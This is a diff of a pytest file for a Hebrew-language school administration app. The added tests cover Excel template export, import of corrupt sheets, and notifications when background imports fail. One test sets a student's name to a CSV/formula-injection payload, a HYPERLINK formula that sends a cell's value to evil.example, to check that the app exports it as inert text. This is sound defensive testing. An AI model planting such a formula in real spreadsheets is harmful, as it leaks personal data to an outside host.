@@ -41,6 +41,40 @@ def test_attendance_template_downloads(client, as_, db):
     assert r.content[:2] == b"PK"
 
 
+def test_results_template_with_formula_like_name_stays_text_and_reimports(client, as_, db):
+    """FIX32 (#284): שם שמתחיל ב-= יוצא בתבנית כטקסט, והתבנית שירדה נקלטת שוב בלי בעיה."""
+    from openpyxl import load_workbook
+
+    from tests.test_attendance import COORD, SEC, make_exam, students_of
+    eid = make_exam(db)
+    st = students_of(db, eid)[0]
+    old = st.first_name
+    st.first_name = '=HYPERLINK("http://evil.example/?x="&A2,"לחצי")'
+    db.commit()
+    try:
+        r = client.get(f"/api/events/{eid}/results/template.xlsx", headers=as_(COORD))
+        assert r.status_code == 200
+        wb = load_workbook(io.BytesIO(r.content))
+        ws = wb.active
+        row = next(row for row in ws.iter_rows(min_row=2) if str(row[0].value) == st.national_id)
+        assert row[1].data_type == "s" and row[1].value.startswith("=HYPERLINK")
+        row[2].value = "נכחה"
+        buf = io.BytesIO()
+        wb.save(buf)
+        h = as_(SEC)
+        p = client.post(f"/api/events/{eid}/results/import", headers=h, files={"file": ("results.xlsx", buf.getvalue())})
+        assert p.status_code == 200, p.text
+        # שאר התלמידות בתבנית בלי נוכחות ולכן בשגיאות; התלמידה עם השם נקלטה כרגיל
+        ok = p.json()["ok"]
+        assert len(ok) == 1 and ok[0]["row"]["ת\"ז"] == st.national_id, p.json()
+        assert all(e["row"]["ת\"ז"] != st.national_id for e in p.json()["errors"])
+        c = client.post(f"/api/imports/{p.json()['import_id']}/commit", headers=h)
+        assert c.status_code == 200 and c.json()["saved"] == 1, c.text
+    finally:
+        st.first_name = old
+        db.commit()
+
+
 # ---------------- משימה 010: רכיב הייבוא, שלב 1 (העלאה ותצוגה מקדימה) ----------------
 
 import os  # noqa: E402
@@ -157,11 +191,13 @@ def test_commit_only_by_uploader(client, as_):
 
 import uuid  # noqa: E402
 
+from fastapi import HTTPException  # noqa: E402
 from fastapi.testclient import TestClient  # noqa: E402
 
 from app.main import app  # noqa: E402
 from app.models import History, ImportStatus, Notification, QuizRecord, StoredFile, User  # noqa: E402
 from app.services import files as files_svc  # noqa: E402
+from .test_route_roles import parse_route_roles  # noqa: E402
 
 QUIZ_HEAD = ["ת\"ז", "פריט", "תאריך", "מקצוע"]
 UNKNOWN_NID = "000000018"
@@ -489,7 +525,9 @@ def test_large_file_is_parsed_in_background(client, as_, db, monkeypatch):
     chana = db.query(User).filter_by(username="chana").one()
     n = db.query(Notification).filter(Notification.user_id == chana.id, Notification.kind == "import_ready",
                                       Notification.ref_id == p["import_id"]).one()
-    assert n.link == "/secretary/imports"
+    # בחנים וצפייה: הקישור חוזר למסך הבחנים, שפתוח גם למרכזת, ושם התצוגה המקדימה נפתחת (FIX60, החלטה 1300)
+    assert n.link == f"/quiz-records?import_id={p['import_id']}"
+    assert "coordinator" in parse_route_roles()["/quiz-records"]
     assert client.post(f"/api/imports/{p['import_id']}/commit", headers=h).status_code == 200
 
 
@@ -502,6 +540,83 @@ def test_background_parse_error_is_reported(client, as_, db, monkeypatch):
     jobs.run_queued()
     r = client.get(f"/api/imports/{p['import_id']}", headers=h).json()
     assert r["status"] == "cancelled" and r["error"].startswith("חסרות עמודות בקובץ")
+    db.expire_all()
+    n = db.query(Notification).filter(Notification.kind == "import_ready", Notification.ref_id == p["import_id"]).one()
+    assert n.link == f"/quiz-records?import_id={p['import_id']}"  # גם על כישלון: למסך שממנו הועלה (FIX60)
+
+
+def _corrupt_sheet(content: bytes) -> bytes:
+    """ZIP תקין עם xl/workbook.xml, אבל ה-XML של הגיליון קטוע: load_workbook עובר, iter_rows נופל."""
+    import zipfile
+    zin = zipfile.ZipFile(io.BytesIO(content))
+    out = io.BytesIO()
+    with zipfile.ZipFile(out, "w") as z:
+        for it in zin.infolist():
+            d = zin.read(it.filename)
+            if it.filename == "xl/worksheets/sheet1.xml":
+                d = d[: len(d) // 2]
+            z.writestr(it, d)
+    return out.getvalue()
+
+
+def test_corrupt_sheet_is_400_not_500(as_, db):
+    """FIX25: גיליון פגום הוא קובץ לא תקין (400), גם בפענוח וגם ב-keep_columns."""
+    c = TestClient(app, raise_server_exceptions=False)
+    bad = _corrupt_sheet(_xlsx([QUIZ_HEAD, ["1", f"x{uuid.uuid4().hex}", "2026-12-01", "תכנות"]]))
+    r = c.post("/api/imports/preview", headers=as_("chana"), data={"kind": "quiz", "context": "{}"},
+               files={"file": ("q.xlsx", bad)})
+    assert r.status_code == 400, (r.status_code, r.text)
+    assert "אינו קובץ אקסל תקין" in r.text
+    with pytest.raises(HTTPException) as e:
+        importer.keep_columns(bad, QUIZ_HEAD)
+    assert e.value.status_code == 400
+
+
+def test_corrupt_sheet_in_background_is_cancelled_and_notified(client, as_, db, monkeypatch):
+    """FIX25: ייבוא ברקע של גיליון פגום לא נשאר "בפענוח": מבוטל עם שגיאה, והמעלה מקבלת "הייבוא נכשל"."""
+    from app.config import settings
+    from app.services import jobs
+    monkeypatch.setattr(settings, "import_background_kb", 0)
+    h = as_("sara")
+    bad = _corrupt_sheet(_xlsx([["ת\"ז", "שם"], ["2", f"y{uuid.uuid4().hex}"]]))
+    p = _upload(client, h, bad, kind="students")
+    runs = [x for x in jobs.run_queued() if x.name == "imports.process"]
+    assert runs and runs[-1].status == "ok", runs[-1].error
+    r = client.get(f"/api/imports/{p['import_id']}", headers=h).json()
+    assert r["processing"] is False and r["status"] == "cancelled"
+    assert "אינו קובץ אקסל תקין" in r["error"]
+    db.expire_all()
+    sara = db.query(User).filter_by(username="sara").one()
+    n = db.query(Notification).filter(Notification.user_id == sara.id, Notification.kind == "import_ready",
+                                      Notification.ref_id == p["import_id"]).one()
+    assert "נכשל" in n.title
+
+
+def test_unexpected_background_error_is_cancelled_and_notified(client, as_, db, monkeypatch):
+    """FIX25: רשת ביטחון ב-process: שגיאה לא צפויה (לא HTTPException) מבטלת את הייבוא עם שגיאה ומודיעה,
+    בלי שורות חלקיות ובלי להפיל את המשימה."""
+    from app.config import settings
+    from app.services import jobs
+    monkeypatch.setattr(settings, "import_background_kb", 0)
+    h = as_("chana")
+    content, _ = _quiz_file(db)
+    p = _upload(client, h, content)
+    real = importer.parse_rows
+
+    def boom(db_, job, lines):
+        real(db_, job, lines[:1])  # שורה אחת כבר נכתבה, ואז נפילה
+        raise RuntimeError("בום")
+    monkeypatch.setattr(importer, "parse_rows", boom)
+    runs = [x for x in jobs.run_queued() if x.name == "imports.process"]
+    assert runs and runs[-1].status == "ok", runs[-1].error
+    r = client.get(f"/api/imports/{p['import_id']}", headers=h).json()
+    assert r["processing"] is False and r["status"] == "cancelled" and r["error"]
+    db.expire_all()
+    assert db.query(ImportRow).filter(ImportRow.import_id == p["import_id"]).count() == 0
+    chana = db.query(User).filter_by(username="chana").one()
+    n = db.query(Notification).filter(Notification.user_id == chana.id, Notification.kind == "import_ready",
+                                      Notification.ref_id == p["import_id"]).one()
+    assert "נכשל" in n.title
 
 
 # ---------- מיגרציה קדימה ואחורה, בלי לאבד את התור ----------
